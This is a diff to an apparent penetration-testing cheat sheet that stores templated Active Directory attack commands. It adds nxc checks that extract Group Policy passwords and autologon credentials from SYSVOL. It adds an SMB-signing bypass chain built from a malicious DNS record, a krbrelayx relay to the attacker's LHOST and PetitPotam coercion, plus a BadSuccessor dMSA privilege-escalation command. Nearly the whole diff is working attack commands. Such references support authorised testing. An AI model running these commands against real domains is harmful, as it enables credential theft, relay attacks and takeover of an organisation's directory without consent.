@@ -507,21 +507,50 @@ adidnsdump {{RHOST}} -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' --outfile d
             {
                 title: "Multiple - Quick-win vulnerability checks (nxc)",
                 description: "Check for known vulnerabilities with nxc modules (detection only).",
-                code: `# 1. SMB: known CVEs, noPac, PrintNightmare, coercion, AD CS
+                code: ``,
+                code_language: bash,
+                command_list: [
+                    {
+                        "description": "CVE enum, GPP, tombstone objects",
+                        "command": `# 1. SMB: known CVEs, noPac, PrintNightmare, coercion, AD CS
 # Note: use the latest nxc version, module names change between releases
 nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M enum_cve -M nopac -M printnightmare -M remove-mic -M coerce_plus -M enum_ca
 
-# 2. LDAP: BadSuccessor (needs a 2025 DC) and pre-2000 computer accounts
+# 2. GPP passwords and autologon credentials in SYSVOL
+nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M gpp_autologin -M gpp_password
+
+# 3. Check if you have tombstone permissions (restore deleted AD object)
+nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M tombstone -o ACTION=query`
+                    },
+                    {
+                        "description": "Bypass SMB signing",
+                        "command": `# 1. Requires two accounts (https://github.com/aas-n/reauthx)
+nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M reauth_swap -o PROBE_USER=user2 PROBE_PASS=Password2
+python3 patchcheck.py '{{DOMAIN}}.{{ROOTDNS}}/{{USERNAME}}:{{PASSWORD}}@{{RHOST}}' --probe 'user2:Passw0rd2'
+
+# 2. Create the variable on the same host you're coercing from
+NAME="$(python3 coerce_name.py {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}} --mode unicode --raw)"
+
+# 3. Add the DNS record to the DC
+bloodyAD -u '{{USERNAME}}' -p '{{PASSWORD}}' -d '{{DOMAIN}}.{{ROOTDNS}}' --host '{{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}}' add dnsRecord "$NAME" {{LHOST}}
+
+# 4. Setup the relay to the target
+python3 krbrelayx.py -t smb://{{RHOST}} --reauth-bypass '{{DOMAIN}}.{{ROOTDNS}}/{{USERNAME}}:{{PASSWORD}}'
+
+# 5. Coerce the target (forcefully authenticate)
+nxc smb {{RHOST}} -u '{{USERNAME}}' -p {{PASSWORD}} -M coerce_plus -o LISTENER="$NAME" M=Petitpotam`
+                    },
+                    {
+                        "description": "BadSuccessor",
+                        "command": `# 1. LDAP: BadSuccessor (needs a 2025 DC) and pre-2000 computer accounts
 nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M badsuccessor -M pre2k
 
-# 2a. BadSuccessor exploit: create a dMSA in an OU you control
+# 1a. BadSuccessor exploit: create a dMSA in an OU you control
 # that inherits the rights of the target account (svc_deploy)
-bloodyAD -k ccache=./ryan.ccache -u ryan.brooks --dc-ip {{RHOST}} --host {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}} -d {{DOMAIN}}.{{ROOTDNS}} add badsuccessor -t "CN=svc_deploy,OU=ServiceAccounts,DC={{DOMAIN}},DC={{ROOTDNS}}" --ou "OU=DMSAHolder,DC={{DOMAIN}},DC={{ROOTDNS}}" pentest_dmsa
+bloodyAD -k ccache=./ryan.ccache -u ryan.brooks --dc-ip {{RHOST}} --host {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}} -d {{DOMAIN}}.{{ROOTDNS}} add badsuccessor -t "CN=svc_deploy,OU=ServiceAccounts,DC={{DOMAIN}},DC={{ROOTDNS}}" --ou "OU=DMSAHolder,DC={{DOMAIN}},DC={{ROOTDNS}}" pentest_dmsa`
+                    },
 
-# 3. GPP passwords and autologon credentials in SYSVOL
-nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M gpp_autologin -M gpp_password
-`,
-                code_language: bash,
+                ]
             },
             {
                 title: "Kerberos - Kerberoasting (GetUserSPNs.py, nxc)",
